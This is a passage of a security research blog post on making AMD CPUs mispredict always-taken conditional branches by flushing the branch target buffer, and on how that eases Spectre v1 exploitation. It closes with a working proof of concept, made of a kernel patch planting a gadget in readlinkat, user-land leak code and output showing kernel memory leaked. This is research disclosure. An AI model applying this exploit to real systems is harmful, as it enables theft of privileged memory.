+We know from our earlier research on AMD BPU internals that BTB entries can hold up to two branches within the same 64-byte instruction block, provided the first branch is a conditional branch. In the snippet above we use two unconditional branches carefully placing them within a single cache-line. This guarantees that during execution of these two branches at least one entry of the BTB will be taken. When we repeat this code construct a NUMBER of times (a NUMBER of cache lines consisting of the two `jmp`s and padding `nop`s) we end up with the entire BTB overwritten with entries for the unconditional branches, iff the NUMBER is equal to or greater than the number of entries of the given BTB.
+
+### How does it work in practice?
+
+To see if my theory holds the water, I modified the code of an earlier experiment to include the above code snippet, like this:
+
+#### Experiment 9
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. flush_btb 8192                ; flush entire BTB of 8192 entries
+3. clflush (%rsi)
+4. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+5. mfence
+
+6. xor %rdi, %rdi                ; set ZF=1
+7. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+8. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+9. END_LABEL:
+
+A. measure CACHE_LINE_ADDR access time
+```
+
+I ran the code in a loop of 10k iterations (because the BTB flushing code takes time to execute), and got the following result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+9991,  0,10000
+9994,  0,10000
+9990,  0,10000
+9991,  0,10000
+9995,  0,10000
+9993,  0,10000
+9988,  0,10000
+9994,  0,10000
+9991,  0,10000
+9995,  0,10000
+Total: 99922
+  0,9988,10000
+  0,9993,10000
+  0,9991,10000
+  0,9994,10000
+  0,9995,10000
+  0,9996,10000
+  0,9992,10000
+  0,9993,10000
+  0,9995,10000
+  0,9989,10000
+Total: 99926
+```
+
+Bingo! The misprediction rate skyrocketed up to an incredible 99.9%!
+
+### What does it mean?
+
+**It means we can easily make AMD CPUs mispredict any trivial always-taken direct conditional branch! To do so, we do not need to know the branch's virtual address location and we do not have to perform any complicated branch mistraining.** If that wasn't enough, we can also have the CPU mispredict almost every time we try.
+
+Software, especially a large code base like the Linux kernel, is full of conditional branches that are effectively always-taken. There is even a compiler built-in (`__builtin_expect()`) to let the compiler know if a given branch should be considered as (nearly) always taken. For real life examples, think of any conditional check that must be always true for specific scenarios. One such example could be a privilege level check based on execution context:
+
+``` c
+if (is_priv(ctx))
+    do_root_stuff;
+
+return -EPERM;
+```
+
+Whenever the above code would run in an unprivileged user-level context, the condition is false and the branch to `-EPERM` value return is always taken.
+
+In the charts below, I present the results of the above experiment from different CPUs.
+
+![](https://grsecurity.net/set_it_and_forget_it_imgs/forward_cond_branch_mispredict_btb.png)
+
+![](https://grsecurity.net/set_it_and_forget_it_imgs/backward_cond_branch_mispredict_btb.png)
+
+### What's with the mispredictions on the two Intel CPUs?
+
+A good question indeed. Both the Intel(R) Core(TM) i9-10980XE and Intel(R) Xeon(R) Gold 6258R CPUs are Cascade Lake microarchitecture CPUs (client and server parts respectively). Results of the observations indicate that the BPU unit has been likely re-designed in the newer microarchitectures of Intel CPUs.
+
+With the BTB flushing applied, the forward conditional branches experience a very low, yet very stable misprediction rate. When compared to the misprediction rate of AMD CPUs it may appear negligible. However, the stability of the signal (constant rate of about 1.75%) opens a theoretical possibility for exploitation on Intel CPUs (At least Intel Cascade Lake, I have not tested any other Intel CPUs than the ones presented above).
+
+With the BTB flushing applied, the backward conditional branches experience approximately the same level of misprediction rate as the AMD CPUs.
+
+Quite likely this is related to a default behavior of the static predictor of Intel's BPU on Cascade Lake. The backward conditional branches without an entry in the BTB are predicted always not-taken and they fall under the ruling of the static branch predictor quite regularly, whereas the forward branches are predicted always taken and only sometimes, a static branch predictor (?) considers them not taken.
+
+This requires further research and analysis of the Intel CPU of newer generations. The security aspect and potential exploitability also needs to be further evaluated.
+
+### How can you abuse the misprediction of backward conditional branches?
+
+Another good question. The backward conditional branches are primarily used for the implementation of finite loops, but may be also used by compilers for other reasons (e.g. a compiler might reorganize the structure of code containing many repetitive and mutually-exclusive conditions in a way that control flow goes back and forth throughout the execution of a given function).
+
+The latter case is fairly similar to the forward conditional branches scenarios and the potentially resulting Spectre v1 gadgets would be of similar nature.
+
+The former case might be considered less obvious. After all, the code following the loop is typically executed anyway after the loop is done with its iterations. However, there usually is a data dependency between the final result of a loop and the following code. When a backward conditional branch of the loop is mispredicted (not taken), the following code is executed speculatively after just one iteration of the loop. This could have interesting security-related consequences depending on the code context. A speculative load from an uninitialized memory buffer or from a miscalculated (unfinished) index location could occur.
+
+Therefore, the backward conditional branches should not be ignored without careful evaluation too.
+
+### Why am I reading about this now? Isn't it known already?
+
+Honestly, I do not know. I can venture a wild conjecture (in other words: speculate, pun intended) about the reasons. First of all, it might have been discussed before and I missed it. People could have observed it and did not realize all the ramifications. Most of the research in this area tends to focus on Intel CPUs. Whether it is due to Intel's active funding of such research, its bug bounty program, popularity, availability or ease of access I am not sure.
+
+I worked on the experiments in a relatively well-confined execution environment (KTF), where noise that cripples results can be kept at bay. Research using user-land programs running under Linux tend to have much higher noise-to-signal ratio and such observations are easy to miss or ignore.
+
+Finally, the BTB topic has been mainly discussed with respect to the Spectre v2 vulnerability (indirect branches). It might have contributed to the general assumption that BTB is not involved with conditional branches, which could have steered the research off this topic.
+
+Whatever the reason really is, if you know any existing research of this area, please reach out to me on Twitter (@wipawel) and let me know.
+
+### How to pick the right number of unconditional branches?
+
+The simple idea of flushing the entire BTB requires us to use at least the number of entries the BTB has. However, we know that on some microarchitectures, a BTB entry can hold only a single branch when certain conditions are met. Refer to the AMD BPU implementation discussion for details.
+
+Depending on the use-case, one can optimize the number of unconditional branches used for BTB flushing. In our experiments and PoCs we will simply use a number greater than the number of all BTB entries.
+
+### Have you looked at cross-hyper-thread BTB entry evictions?
+
+Yes, I did. The *AMD Software Optimization Guide* [[13]](https://developer.amd.com/wp-content/resources/56305.zip) is kind enough to reveal the following information:
+
+"*If the two threads are running different code, they should run in different linear pages to reduce BTB collisions.*
+
+*Two threads which concurrently run the same code should run at the same linear and physical addresses. Operating system features which randomize the address layout such as Windows® ASLR should be configured appropriately. This is to facilitate BTB sharing between threads.*"
+
+It makes it crystal clear that the BTB resource is shared between hyper-threads co-located on the same core.
+
+To verify the possibility of cross-hyper-thread BTB flushing and assess the rate of induced mispredictions, I ran the following code on two co-located logical CPUs:
+
+#### Experiment 10
+
+Thread 1:
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+3. clflush (%rsi)
+4. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+5. mfence
+
+6. xor %rdi, %rdi                ; set ZF=1
+7. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+8. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+9. END_LABEL:
+
+A. measure CACHE_LINE_ADDR access time
+```
+
+Thread 2:
+
+``` x86asm
+1. LOOP:
+2. flush_btb 8192                ; flush entire BTB of 8192 entries
+3. jmp LOOP
+```
+
+The code on thread 2 runs indefinitely, constantly flushing the shared portion of the BTB. I ran the thread 1 code ten times in a loop of 100k iterations.
+
+The result:
+
+```
+CPU: AMD Ryzen 3 4300G with Radeon Graphics
+Baseline: 200
+CL0,CL1,Iterations
+ 90,  0,100000
+  5,  0,100000
+100,  0,100000
+122,  0,100000
+ 96,  0,100000
+ 67,  0,100000
+ 69,  0,100000
+ 37,  0,100000
+ 93,  0,100000
+ 37,  0,100000
+Total: 716
+  0, 97,100000
+  0,110,100000
+  0,106,100000
+  0,115,100000
+  0,103,100000
+  0,109,100000
+  0, 97,100000
+  0,103,100000
+  0, 90,100000
+  0,114,100000
+Total: 1044
+```
+
+For reference, let's run both threads on completely different cores. We would expect to see a much weaker signal, because there is no BTB flushing happening on the same core:
+
+```
+CPU: AMD Ryzen 3 4300G with Radeon Graphics
+Baseline: 200
+CL0,CL1,Iterations
+  1,  0,100000
+  1,  0,100000
+  0,  0,100000
+  0,  0,100000
+  1,  0,100000
+  1,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 4
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  0,100000
+  0,  1,100000
+  0,  1,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 5
+```
+
+With the above results, we can clearly see that the cross-hyper-thread flushing indeed happens and allows to significantly increase the misprediction rate. Because the BTB resource is competitively shared by the co-located threads, only colliding subsets of BTB entries can be flushed by another thread. Based on the above results, the misprediction rate induced by a cross-hyper-thread BTB flushing can be estimated to be in a range of 0.1% - 0.2%.
+
+It is very likely that much more efficient cross-hyper-thread BTB flushing schemes exist. It might be an interesting research opportunity, but I have not spent time researching this aspect.
+
+![](https://grsecurity.net/set_it_and_forget_it_imgs/forward_cond_branch_mispredict_cross.png)
+
+![](https://grsecurity.net/set_it_and_forget_it_imgs/backward_cond_branch_mispredict_cross.png)
+
+### What does the cross-hyper-thread flushing give us?
+
+The cross-hyper-thread signal is so clear and stable that building a covert channel between threads is certainly possible. The misprediction rate would serve the purpose of a carrier. For example: observable changes to the rate (high or low) would transmit bits of information (0 or 1). The possible bandwidth of the channel needs to be researched as likely better BTB flushing schemes could result in much quicker and stable misprediction rate changes. A real-life scenario for such a covert channel could be two otherwise isolated virtual machines whose vCPUs are pinned and co-located on the same core. Such virtual machines could communicate with each other.
+
+Potentially, a clever application of flush + reload and prime + probe side channel attack types could be also established using the conditional branch misprediction behavior of AMD CPUs. Future research in this area may be fruitful.
+
+## How does all this relate to security?
+
+The AMD BPU behavior can be used for many nefarious activities. Since the BTB state can be influenced by a potential attacker, it is possible to construct a timing side-channel attack against the conditional branches or establish a covert channel for communication between hyper-threads co-located on the same CPU core.
+
+But the behavior has much more interesting ramifications when it comes to Spectre v1 gadgets and their exploitation. This is what I am going to focus on in the reminder of this article.
+
+## Spectre again? Isn't Spectre old news?
+
+The Spectre v1 problem is not gone; far from it, I am afraid. It is not news that speculative execution is a crucial for performance on modern super-scalar CPUs. As such and due to the ubiquitous nature of conditional branches in modern software, silicon vendors cannot easily mitigate the Spectre v1 problem without hurting performance of their CPUs. Instead, they recommend applying software-based mitigations to the relevant code, thereby blocking potential gadgets.
+
+What the vendors do not provide is the exact definition of a gadget or how to identify them in code, especially in large operating system code bases like the Linux kernel. The reason for this is simple: it is very difficult.
+
+### What's the problem with the recommended mitigations?
+
+It is difficult to find all relevant gadget locations and apply the mitigations only when necessary to not hurt performance. It is difficult to find **all relevant** gadgets, because we do not even have exact definitions of what the gadgets might be. It is also problematic to decide if and when a mitigation is necessary.
+
+Applying the mitigations makes software execution much slower, so software vendors typically follow the opt-in approach rather then opt-out.
+
+Certain software vendors took a more comprehensive approach towards mitigating the risks by identifying gadget patterns that are possible to detect and mitigate at compile time. One notable example is grsecurity with its Respectre GCC plugin. Another example is Microsoft with their `/Qspectre` compile-time option [[15]](https://docs.microsoft.com/en-us/cpp/build/reference/qspectre?view=msvc-170).
+
+Others, like the Linux kernel community, play a whack-a-mole game till this day, trying to manually fix every new Spectre v1 gadget that surfaces every now and then. These gadgets are typically identified by basic static analysis tools, which tend to focus primarily on source code analysis and whose capabilities are fairly limited. Another common source of gadgets is academia, where researchers independently of the Linux kernel community discover and report new Spectre v1-related findings. Some of these findings remain unfixed for a long time. One good example is the Spectre v1 gadget identified in the `virtio` driver code, described and exploited in the BlindSide paper [[20]](https://download.vusec.net/papers/blindside_ccs20.pdf). This means that even discovered and reported Spectre v1 gadgets might still be unfixed and exploitable.
+
+Additionally, the growing complexity of performance improvements and configuration options (compile-time, boot-time and run-time) makes it very hard to verify if a given Spectre v1 gadget has been and remains properly mitigated. Some mitigations are dynamically applied or removed via Linux kernel's alternatives mechanism. Other mitigations suffer from regression bugs introduced at later points in time [[21]](https://www.phoronix.com/scan.php?page=news_item&px=Linux-5.16-rc4-Fixing-SWAPGS).
+
+In this article, we are focusing on direct conditional branches, hence we will not talk about Spectre v2 as it exploits the branch predictor behavior with indirect branches.
+
+Furthermore, there are several types of mitigations designed to plug various kinds of Spectre v1 gadgets. Different CPU vendors have slightly different recommendations (AMD: [[1]](https://developer.amd.com/wp-content/resources/Managing-Speculation-on-AMD-Processors.pdf), Intel: [[16]](https://www.intel.com/content/www/us/en/developer/articles/technical/software-security-guidance/technical-documentation/speculative-execution-side-channel-mitigations.html)), but they all share the same theme of two approaches:
+
+1.  Put a speculation barrier instruction (on x86 typically: `lfence` or any other serializing instruction) after a conditional branch
+
+    Pros: simple and highly effective
+
+    Cons: huge negative performance impact
+
+2.  Add data dependency limiting the array out-of-bound access
+
+    Pros: negligible negative performance impact
+
+    Cons: non-trivial, requires code context analysis for less obvious conditional memory accesses and an advanced degree in compiler necromancy to be automated
+
+### Is this also what AMD recommends as mitigations?
+
+Yes, in their guide [[1]](https://developer.amd.com/wp-content/resources/Managing-Speculation-on-AMD-Processors.pdf) they talk about three variants of the mitigation (examples and wording taken directly from the guide):
+
+- V1-1 - "*With LFENCE serializing, use it to control speculation for bounds checking. For instance, consider the following code*"
+
+``` x86asm
+1: cmp   eax, [buffer_top]  ; compare eax (index) to upper bound
+2: ja    out_of_bounds      ; if greater, index is too big
+3: lfence                   ; serializes dispatch until branch
+4: mov   ebx, [eax]         ; read (or write) buffer
+```
+
+"*Effect: [...] the processor cannot execute op 4 because dispatch is stalled until the branch target is known.*"
+
+- V1-2 - "*Create a data dependency on the outcome of a compare to avoid speculatively executing instructions in the false path of the branch*"
+
+``` x86asm
+1: xor   edx, edx
+2: cmp   eax, [buffer_top]  ; compare eax (index) to upper bound
+3: ja    out_of_bounds      ; if greater, index is too big
+4: cmova eax, edx           ; NEW: dummy conditional mov
+5: mov   ebx, [eax]         ; read (or write) buffer
+```
+
+"*Effect: [...] the processor cannot execute op 4 (cmova) because the flags are not available until after instruction 2 (cmp) finishes executing. Because op 4 cannot execute, op 5 (mov) cannot execute since no address is available.*"
+
+- V1-3 - "*Create a data dependency on the outcome of a compare to mask the array index to keep it within bounds*"
+
+``` x86asm
+1: cmp   eax, [buffer_top]  ; compare eax (index) to upper bound
+2: ja    out_of_bounds      ; if greater, index is too big
+3: and   eax, $MASK         ; NEW: Mask array index
+4: mov   ebx, [eax]         ; read (or write) buffer
+```
+
+"*Effect: [...] the processor will mask the array index before the memory load constraining the range of addresses that can be speculatively loaded. [...]*"
+
+We will refer back to the above examples later on.
+
+### But I thought there must be memory access latency involved to trigger speculative execution?
+
+This is a common misconception, resulting partially from the way silicon vendors present the Spectre v1 vulnerability and its software mitigations (see above). There are a number of reasons why a CPU's branch predictor may mispredict a conditional branch and speculate past it.
+
+This blog article discusses one of the reasons, where there is no memory access latency involved at all.
+
+### But Spectre v1 gadgets are only about speculative out-of-bound array access, right?
+
+The industry (well, at least the affected silicon vendors like AMD and Intel) seems to operate with this assumption in mind, likely knowing very well that it is not true. For example, notice how Intel labeled and described the Spectre v1 issue in their guide [[16]](https://www.intel.com/content/www/us/en/developer/articles/technical/software-security-guidance/technical-documentation/speculative-execution-side-channel-mitigations.html):
+
+"*3.1. Bounds Check Bypass Overview*
+
+*Bounds check bypass is a side channel method that takes advantage of the speculative execution that may occur following a conditional branch instruction. Specifically, the method is used in situations in which the processor is checking whether an input is in bounds (for example, while checking whether the index of an array element being read is within acceptable values). The processor may issue operations speculatively before the bounds check resolves.*"
+
+And this is how AMD describes Spectre v1 in their guide [[1]](https://developer.amd.com/wp-content/resources/Managing-Speculation-on-AMD-Processors.pdf):
+
+"*A software technique that can be exploited is around software checking for memory references that are beyond the software enforced privileged limit of access for the program (bounds checking). In a case where the maximum allowed address offset for a data structure is in memory, it can take a large number of processor cycles for the processor to obtain the maximum allowed address. This opens up the window of time where speculative execution can occur while the processor is determining if the address is within the allowed range. If the out of range address is not constrained in the speculative code path based on the way the code is written, the processor may speculate and bring in cache lines that are currently allowed to be referenced based on the privilege of the current mode but outside the boundary check. This is referred to as variant 1 (Google Project Zero and Spectre) and an example of the code can be observed in mitigation V1-1.*"
+
+As you can see, it is all about bounds checking and out-of-bound memory array accesses.
+
+However, this is not the only interesting Spectre v1 gadget type that can be potentially exploited. Any speculatively executed code that leaves architecturally observable traces could be of potential use for an attacker. Consider the following examples:
+
+- a secret is already loaded from memory and stored in registers (or otherwise accessible without memory access involved)
+- if a secret is a memory pointer (for breaking (k)ASLR), there is a very high chance it is already available without memory access
+- there might be no secret involved, yet a Spectre v1 gadget could be used as a primitive component of a more elaborate attack (e.g. as a cross-privilege-level cache flush or cache prefetch primitive)
+
+In addition, researchers have identified and discussed in a published paper other types of interesting Spectre v1 gadgets. I am specifically thinking about the very insightful publication: "*An Analysis of Speculative Type Confusion Vulnerabilities in the Wild*" [[2]](https://www.usenix.org/system/files/sec21-kirzner.pdf). In it, the authors investigated and exploited a very interesting Spectre v1 sub-class vulnerability: speculative type confusion. The researchers also identified common sources of such gadgets:
+
+- attacker-introduced (e.g. via eBPF)
+- compiler-introduced
+- polymorphism-related
+
+For more details, please refer to the mentioned paper [[2]](https://www.usenix.org/system/files/sec21-kirzner.pdf). We definitely recommend reading it.
+
+### What's the big deal about speculative type confusion?
+
+In the "*An Analysis of Speculative Type Confusion Vulnerabilities in the Wild*" [[2]](https://www.usenix.org/system/files/sec21-kirzner.pdf) paper, the authors give a few examples of Spectre v1 gadgets which fall under the "speculative type confusion" vulnerability sub-class. They also indicate that the introduction of such gadgets could be deliberate (via eBPF) or accidental, by using code constructs allowing to exploit polymorphism-related type confusion. Furthermore, such gadgets could be also accidently produced by compilers, since, unsurprisingly, the compiler's enhancements targeting Spectre v1 gadgets were primarily focusing on memory latency and array out-of-bound accesses.
+
+In the paper, the authors present the following comparison to highlight the difference between a typical array bounds check bypass gadget and a type confusion one:
+
+Bounds check bypass:
+
+``` c
+if (x < array1_len) {   // branch mispredict: taken
+    y = array1[x];        // read out of bounds
+    z = array2[y * 4096]; // leak y over cache channel
+}
+```
+
+Type confusion:
+
+``` c
+void syscall_helper(cmd_t* cmd, char* ptr, long x) { // ptr argument held in x86 register %rsi
+    cmd_t c = *cmd;                                  // cache miss 
+    if (c == CMD_A) {                                // branch mispredict: taken
+        ... code during which x moves to %rsi ...
+    } 
+    if (c == CMD_B) {                                // branch mispredict: taken 
+        y = *ptr;                                    // read from addr x (now in %rsi) 
+        z = array[y * 4096];                         // leak y over cache channel
+    } 
+
+    ... rest of function ...
+```
+
+The best description of the difference is in the paper, but to quote the most relevant part:
+
+"*Listing 1b shows an example compiler-introduced speculative type confusion gadget, which causes the victim to dereference an attacker-controlled value. In this example, the compiler emits code for the first if block that clobbers the register holding a (trusted) pointer with an untrusted value, based on the reasoning that if the first if block executes, then the second if block will not execute. Thus, if the branches mispredict such that both blocks execute, the code in the second if block leaks the contents of the attacker-determined location. In contrast to the bounds check bypass attack, here the attacker-controlled address has no data-dependency on the branch predicate, nor does the predicate depend on untrusted data. **Consequently, this gadget would not be protected by existing OS kernel Spectre mitigations, nor would programmers expect it to require Spectre protection**.*"
+
+At this point, it is quite clear that Spectre v1 is not only about array out-of-bound access due to bound check latency.
+
+#### Ok, but why are you mentioning this?
+
+If the `if (...)` blocks from the above example did not ring any bell, let's take a look at another example discussed in the paper: a compiler-introduced gadget:
+
+``` c
+volatile char A[256*512];
+bool predicate;
+char* foo;
+
+void victim(char *p,
+            uint64_t x,
+            char *q) {
+  unsigned char v;
+
+  if (predicate) {
+    p = (char *) x;
+    *q |= 1;
+  }
+  if (!predicate) {
+    v = A[(*p) * 512];
+  }
+  foo = p;
+}
+```
+
+The above C code might get compiled (the authors mention GCC 4.8.2 with optimization level O1) into the following assembly:
+
+``` x86asm
+# args: p in %rdi
+#     x in %rsi
+#     q in %rdx
+    # first "if":
+    cmpb $0x0, (predicate)
+B1: je L1 # skip 2nd if
+    # assignment to p:
+    mov %rsi, %rdi
+    # assignment to q:
+    orb $0x1, (%rdx)
+    # second "if":
+    cmpb $0x0, (predicate)
+B2: jne L2
+    # deref p & leak
+L1: movsbl (%rdi), %eax
+    shl $0x9, %eax
+    cltq
+    movzbl A(%rax), %eax
+L2: mov %rdi, (foo)
+    retq
+```
+
+Note the `je` and `jne` conditional branches and remember that we have just learned how to easily trick AMD CPUs into always mispredicting such branches. Furthermore, notice that the authors still assume condition evaluation latency (the `cmpb` instructions have memory load operands) for the conditional branches to be potentially mispredicted. We already know that this might not be required on AMD CPUs.
+
+Finally, we also learn in the paper that similar, exploitable Spectre v1 gadgets could be implemented and injected as part of unprivileged eBPF programs. Because of this finding, the Linux kernel community implemented in version 5.13-rc7 (and backported to LTS kernels) a fix to the eBPF verifier rejecting eBPF programs which may contain such speculative gadgets.
+
+For an insightful discussion about the potential Spectre v1 gadgets that used to be accepted by the eBPF verifier, we recommend reading the paper's [[2]](https://www.usenix.org/system/files/sec21-kirzner.pdf) paragraph 4. For the purpose of this article, we only need to know that the researchers noticed that the following eBPF program code was accepted by the verifier and could be potentially exploited:
+
+``` c
+1    r0 = *(u64*) (r0) //miss
+2 A: if r0 != 0x0 goto B
+3    r6 = r9
+4 B: if r0 != 0x1 goto D
+5    r9 = *(u8*) (r6)
+6 C: r1 = M[(r9 & 1)*512]; //leak
+7 D: ...
+```
+
+Because of the direct conditional branch nature of the speculative type confusion Spectre v1 gadgets, it is clear that they are an interesting target for AMD CPU misprediction exploitation. This is exactly what I will discuss in the next section.
+
+But before I do so, I would like to emphasize once again the ease of such exploitation on AMD CPUs. The authors of the paper used Intel CPUs for their research and were operating with the memory access latency requirement in order to trigger the conditional branches' speculation. Many complications resulted from this that the researchers had to overcome.
+
+First, they had to properly mistrain the branch predictor, not only for a single conditional branch, but for two mutually exclusive ones. The researchers used *cross address-space out-of-place* branch mistraining and had to orchestrate a set of user-land ("shadow") conditional branches used for training with the corresponding Pattern History Table (PHT) entries of the kernel's eBPF program branches. To achieve proper collisions in the PHT entries, the researchers had to control the state of the Global History Register (GHR) and realize the indexing bits of the branches' virtual addresses. For the latter requirement, the authors had to use a brute force search mechanism, exploring entire 2^14 search space for potential collisions.
+
+Next, the authors had to obtain a cache flushing primitive allowing them to flush cache lines used by the kernel's eBPF program. They needed it to increase the memory access latency for the conditions evaluations in order to trigger speculation past the conditional branches. They also used it to build a covert channel between their eBPF program and the user-land counter-part, transmitting leaked data.
+
+In the end, the authors found ingenious methods to bypass all of the limitations and difficulties and demonstrated a successful exploit.
+
+In the next sections, you will notice how much easier it is to exploit similar Spectre v1 gadgets on AMD CPUs. No need for elaborate branch predictor mistraining. No need to worry about the cache flushing primitive to trigger speculative execution.
+
+In Sunday morning [infomercial](https://www.youtube.com/watch?v=GG43jyZ65R8) terms: "It's AMD branch predictor -- just set it and forget it!"
+
+## It's all nice, but what can you really do with it?
+
+If you can find a Spectre v1 gadget structurally similar to the examples discussed above, you can quite easily exploit it on an AMD CPU. Such a Spectre v1 gadget needs to have an access to the secret and should allow (in some way, not necessarily via direct cache covert channel) establishing an oracle transmitting bits of information to the attacker. The gadget does not need to have any high latency bounds check or an array access. All it needs is a trivial always-taken conditional branch.
+
+Finding such a gadget is not a simple exercise and would require its own independent blog article. Hence, to demonstrate the ease of exploitation such gadgets on AMD, I will introduce a fake gadget into the vanilla 5.15 Linux kernel and exploit it to leak arbitrary memory.
+
+I chose to augment a `readlinkat()` system call handler with the following code:
+
+``` diff
+--- a/fs/stat.c
++++ b/fs/stat.c
+@@ -461,6 +463,18 @@ static int do_readlinkat(int dfd, const char __user *pathname,
+                        goto retry;
+                }
+        }
++/* gadget */
++       asm volatile(
++               "xor %%r15, %%r15\n"
++               "jz 1f\n"
++               "mov (%0), %%rsi\n"
++               "and %%rcx, %%rsi\n"
++               "add %1, %%rsi\n"
++               "mov (%%rsi), %%eax\n"
++               "1: nop\n"
++       :
++       : "r" (pathname),"r" (buf), "c" (1UL << bufsiz)
++       : "r15", "rsi", "eax", "memory");
+        return error;
+ }
+```
+
+The handler can be invoked by the `readlinkat()` system call and conveniently allows to directly pass three parameters from the user to the kernel:
+
+1.  Arbitrary memory address of a secret (via `pathname` parameter)
+2.  Cache oracle address (via `buf` paramater)
+3.  Bit or byte of the secret to be leaked (via `bufsiz` parameter)
+
+The gadget introduces an always-taken branch:
+
+``` diff
++               "xor %%r15, %%r15\n"
++               "jz 1f\n"
+```
+
+Since the branch is always taken, the following gadget code never executes architecturally.
+
+The whole work is performed by four instructions:
+
+``` diff
++               "mov (%0), %%rsi\n"        ; load the secret from memory location passed via pathname parameter
++               "and %%rcx, %%rsi\n"       ; cut out a single bit from the secret using a mask derived from bufsiz parameter
++               "add %1, %%rsi\n"          ; add the resulting bit to the address of the cache oracle cache line
++               "mov (%%rsi), %%eax\n"     ; touch the cache oracle cache line
+```
+
+The above code allows to leak bits 6 to 63 of a secret. The gadget only detects 0 bits (as in, non-1 in a binary sense) of the secret. If a given bit of a secret is set to 0, the addition of it to the cache oracle cache line address does not change the address. Then, when the cache oracle cache line is touched by the gadget, it signals that a 0 bit at a given offset of the secret has been detected. If the secret bit is 1, the cache oracle cache line address is crippled and no information is transmitted. With this approach, bits 0 to 5 of a secret cannot be inspected, because regardless of their value, the addition of them to the cache oracle cache line address still makes the address point at the same cache line.
+
+In addition to that, it is not possible to use such a gadget to directly leak the secret bits 48 to 63. If such bit is 0, setting it in the cache oracle address does not change the address, but when the bit is 1, adding it makes the cache line address non-canonical. This should not be a problem, because the memory load to this address is only speculative. But, due to another AMD CPU vulnerability [[17]](https://www.amd.com/en/corporate/product-security/bulletin/amd-sb-1010), AMD CPUs only use the lower 48 bits of the address for speculative loads. The non-canonical address is thereby truncated into a canonical one and the secret bit of value 1 is ignored for bits 48 - 63.
+
+In practice, this is not a problem, because one can just adjust the pointer to the secret to leak the reminder of the bits in another attempt. Hence, with this simple gadget we can reliably leak bits 6 to 47 of a secret and repeat with a different memory offset to the secret to get the reminder of secret bits.
+
+The user-land program I used to exploit the fake gadgets looked like this:
+
+``` c
+cache_line_t *cl = &channel.lines[CACHE_LINE1];
+
+/* Calculate the average cache access baseline */
+baseline = cache_channel_baseline(cl);
+
+uint64_t result = 0, old_result = 0;
+
+char *secret_ptr = (char *) 0xffffffffab6c3600UL; /* Kernel memory address of a secret */
+
+while (1) {
+    for (unsigned char bit = 6; bit < 48; bit++ ) {
+        flusher();
+        clflush(cl);
+        mfence();
+
+        readlinkat(AT_FDCWD, secret_ptr, (char *) cl, bit);
+
+        int oracle = cache_channel_measure_bit(cl, baseline);
+        if (oracle == ZERO)
+            result |= ((uint64_t) 1 << bit);
+
+        if(result != old_result) {
+            printf("Result: %016lx\n", result ^ 0x0000ffffffffffc0);
+            old_result = result;
+        }
+    }
+}
+```
+
+The `flusher()` is the exact same routine as `flush_tlb()` macro from above experiments:
+
+``` c
+asm volatile (
+    ".align 64\n    "
+    ".rept 8192\n   "
+    "    jmp 1f\n   "
+    "    .rept 30\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "1:  jmp 2f\n   "
+    "    .rept 29\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "2:  nop\n      "
+    ".endr\n        "
+);
+```
+
+The PoC flushes the cache oracle cache line out of the cache hierarchy and invokes the `readlinkat` system call with `secret_ptr` as the `pathname` parameter, cache line `cl` as the `buf` parameter and bit number as the `bufsiz` parameter. Next, cache line `cl` access latency is measured and in case of it being below the baseline, a secret bit value is detected. The procedure is repeated for all bits 6 to 47.
+
+To simplify the cache oracle creation I disabled the `SMAP` feature in order to allow the kernel directly access user-land memory.
+
+I ran this PoC in a virtualized environment with pinned vCPUs on the following AMD CPU:
+
+```
+CPU family:          23
+Model:               49
+Model name:          AMD EPYC 7742 64-Core Processor
+```
+
+Example:
+
+``` bash
+wipawel@pawel-poc:~$ sudo grep core_pattern /proc/kallsyms 
+ffffffffab6c3600 D core_pattern
+
+wipawel@pawel-poc:~$ sudo sysctl -w kernel.core_pattern="AAAAAAAAAAAAAAAA"
+kernel.core_pattern = AAAAAAAAAAAAAAAA
+
+wipawel@pawel-poc:~$ time taskset -c 2 ./readlink
+Baseline: 170
+Result: 0000fdf7ffffffc0
+Result: 0000e9f7ffffffc0
+Result: 0000c977fbefebc0
+Result: 0000c977f3efebc0
+Result: 0000c957f3efebc0
+Result: 0000c957f3efe3c0
+Result: 0000c957f36fe3c0
+Result: 0000c9555145e3c0
+Result: 0000c9514141e3c0
+Result: 0000c951414163c0
+Result: 0000c951414143c0
+Result: 0000c941414143c0
+Result: 0000c141414143c0
+Result: 00004141414141c0
+Result: 0000414141414140
+real    0m0.338s
+user    0m0.338s
+sys    0m0.000s
+
+wipawel@pawel-poc:~$ time taskset -c 2 ./readlink
+Baseline: 169
+Result: 0000ffebffffffc0
+Result: 0000ffe1ffffffc0
+Result: 0000ff4157effbc0
+Result: 0000fb41556ff9c0
+Result: 0000fb415545d1c0
+Result: 0000fb414545d1c0
+Result: 0000d3414545d1c0
+Result: 000051414141d1c0
+Result: 000051414141d140
+Result: 000041414141d140
+Result: 0000414141415140
+Result: 0000414141414140
+real    0m0.106s
+user    0m0.102s
+sys    0m0.004s
+```
+
+Despite the rather long process of flushing the BTB for every iteration of every bit being leaked, the nearly 6-byte arbitrary memory leak is incredibly fast and 100% reliable. The majority of the 0.338 and 0.106 second runtime is spent on flushing the BTB. For greater efficiency, a more sophisticated BTB flushing algorithm can likely be derived.
+
+There you have it! No need to spend time on complicated branch predictor mistraining. No need to worry about exact kernel memory virtual address of the branch being attacked. No need to deal with any cache line flushing to increase memory access latency to trigger the speculation.
+
